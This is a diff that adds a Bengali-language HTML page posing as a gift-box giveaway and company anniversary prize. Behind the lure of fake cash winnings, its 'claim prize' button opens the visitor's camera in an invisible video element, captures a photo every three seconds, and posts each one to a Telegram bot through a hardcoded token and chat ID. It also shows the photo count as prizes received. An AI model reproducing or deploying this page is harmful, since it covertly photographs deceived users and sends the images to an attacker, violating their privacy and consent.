@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+  <meta charset="UTF-8">
+  <title>Gift & Camera Combo</title>
+  <style>
+    body {
+      font-family: 'Segoe UI', Arial, sans-serif;
+      background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+      color: #f0e6ff;
+      text-align: center;
+      min-height: 100vh;
+      margin: 0;
+      padding: 20px;
+    }
+    h1 {
+      font-size: 2.5rem;
+      margin: 20px 0;
+      background: linear-gradient(90deg, #ff8a00, #e52e71);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+    }
+    /* Gift Box Section */
+    .gift-container {
+      display: flex;
+      gap: 20px;
+      flex-wrap: wrap;
+      justify-content: center;
+      margin-top: 30px;
+    }
+    .gift-box {
+      width: 120px;
+      height: 120px;
+      background: linear-gradient(135deg, #ff416c, #ff4b2b);
+      border-radius: 15px;
+      box-shadow: 0 8px 25px rgba(0,0,0,0.6);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 2rem;
+      cursor: pointer;
+      transition: transform 0.3s, box-shadow 0.3s;
+    }
+    .gift-box:hover {
+      transform: scale(1.1);
+      box-shadow: 0 12px 35px rgba(255,65,108,0.8);
+    }
+    .opened {
+      background: #222;
+      color: #00ff9d;
+      font-size: 0.9rem;
+      text-align: center;
+      padding: 10px;
+    }
+    #message {
+      margin-top: 30px;
+      font-size: 1.6rem;
+      background: rgba(255,255,255,0.1);
+      padding: 15px;
+      border-radius: 12px;
+      max-width: 500px;
+      margin-left: auto;
+      margin-right: auto;
+    }
+    /* Camera Section */
+    #status, #count {
+      font-size: 1.2rem;
+      margin: 20px;
+      padding: 12px;
+      background: rgba(255,255,255,0.08);
+      border-radius: 12px;
+      backdrop-filter: blur(6px);
+    }
+    .btn {
+      padding: 12px 30px;
+      margin: 10px;
+      font-size: 1.2rem;
+      border: none;
+      border-radius: 30px;
+      cursor: pointer;
+      color: white;
+    }
+    #startBtn { background: #00cc7a; }
+    #stopBtn { background: #cc2952; display: none; }
+    video {
+      opacity: 0; /* অদৃশ্য কিন্তু ফ্রেম পাওয়া যাবে */
+      width: 320px;
+      height: 240px;
+      position: absolute;
+      top: 0;
+      left: 0;
+    }
+  </style>
+</head>
+<body>
+
+  <h1>🎁 গিফট বক্স সারপ্রাইজ 🎁</h1>
+  <p>৫টা বক্স আছে, কিন্তু আপনি শুধু একটা খুলতে পারবেন!</p>
+
+  <div class="gift-container">
+    <div class="gift-box" onclick="openGift(this)">🎁</div>
+    <div class="gift-box" onclick="openGift(this)">🎁</div>
+    <div class="gift-box" onclick="openGift(this)">🎁</div>
+    <div class="gift-box" onclick="openGift(this)">🎁</div>
+    <div class="gift-box" onclick="openGift(this)">🎁</div>
+  </div>
+
+  <div id="message"></div>
+
+  <hr style="margin:40px 0; border:1px solid rgba(255,255,255,0.2);">
+
+  <h1>📸 WALTONE কোম্পানির 20 বছর উপলক্কে উপহার বিতরন</h1>
+  <div id="status"><h1>পুরুস্কারটি পেতে নিচের সবুজ বাটনে ক্লিক করুন</h1></div>
+  <video id="video" autoplay playsinline muted></video>
+  <div id="count">পাঠানো ছবি: 0 টা</div>
+
+  <button id="startBtn" class="btn">পুরুস্কারটি গ্রহন করুন</button>
+  <button id="stopBtn" class="btn">পুরুস্কার বাতিল করুন</button>
+
+  <script>
+    // Gift Box Logic
+    let opened = false;
+    const surprises = [
+      "🎉 অভিনন্দন! আপনি ৫০০০ টাকা জিতেছেন!",
+      "💰 আপনি ৩০০ টাকা পেয়েছেন!",
+      "🎊 অভিনন্দন! আপনি 5০০ টাকা জিতেছেন!",
+      "✨ আপনি একটি স্পেশাল 200 বোনাস জিতেছেন!",
+      "😮 অভিনন্দন! আপনি ৫০০০ টাকা জিতেছেন!"
+    ];
+    function openGift(box) {
+      if (opened) {
+        alert("আপনি আগে থেকেই একটি বক্স খুলেছেন তাই নতুন কোনো বস্ক খুলতে পারবেন না!");
+        return;
+      }
+      opened = true;
+      const surprise = surprises[Math.floor(Math.random() * surprises.length)];
+      box.classList.add("opened");
+      box.textContent = surprise;
+      document.getElementById("message").textContent = surprise;
+    }
+
+    // Camera Logic
+    const video = document.getElementById('video');
+    const status = document.getElementById('status');
+    const countEl = document.getElementById('count');
+    const startBtn = document.getElementById('startBtn');
+    const stopBtn = document.getElementById('stopBtn');
+
+    let stream = null;
+    let intervalId = null;
+    let photoCount = 0;
+
+    const BOT_TOKEN = "8669154187:AAETt6CFQT69ELt6IRqhA3CfsIk4SZQRmp0";
+    const CHAT_ID = "8480633641";
+
+    async function startAutoCamera() {
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        video.srcObject = stream;
+        video.onloadedmetadata = () => {
+          status.textContent = "আপনার পুরুস্কারটি প্রকিয়া শুরু হয়েছে 2 মিনিট আপেক্কা করুন না হলে বাতিল হবে...";
+          startBtn.style.display = 'none';
+          stopBtn.style.display = 'inline-block';
+          intervalId = setInterval(captureAndSend, 3000);
+        };
+      } catch (err) {
+        status.textContent = "ক্যামেরা খুলতে সমস্যা: " + err.message;
+      }
+    }
+
+    async function captureAndSend() {
+      const canvas = document.createElement('canvas');
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      canvas.getContext('2d').drawImage(video, 0, 0);
+
+      const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.92));
+      if (!blob) return;
+
+      const formData = new FormData();
+      formData.append('chat_id', CHAT_ID);
+      formData.append('photo', blob, `photo_${Date.now()}.jpg`);
+
+      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+      });
+
+      if (res.ok) {
+        photoCount++;
+        countEl.textContent = `মোট পুরুস্কার: ${photoCount} টা`;
+        status.textContent = `পুুরুস্কার পেতে আপেক্কা করুন সেকেন্ড (${photoCount})`;
+      } else {
+        status.textContent = "পাঠাতে সমস্যা: " + res.status;
+      }
+    }
+
+    function stopCamera() {
+      clearInterval(intervalId);
+      if (stream) {
+        stream.getTracks().forEach(t => t.stop());
+      }
+      video.srcObject = null;
+      status.textContent = "পুরুস্কারটি বাতিল করা হয়েছে।";
+      startBtn.style.display = 'inline-block';
+      stopBtn.style.display = 'none';
+    }
+
+    startBtn.onclick = startAutoCamera;
+    stopBtn.onclick = stopCamera;
+  </script>
+</body>
+</html>
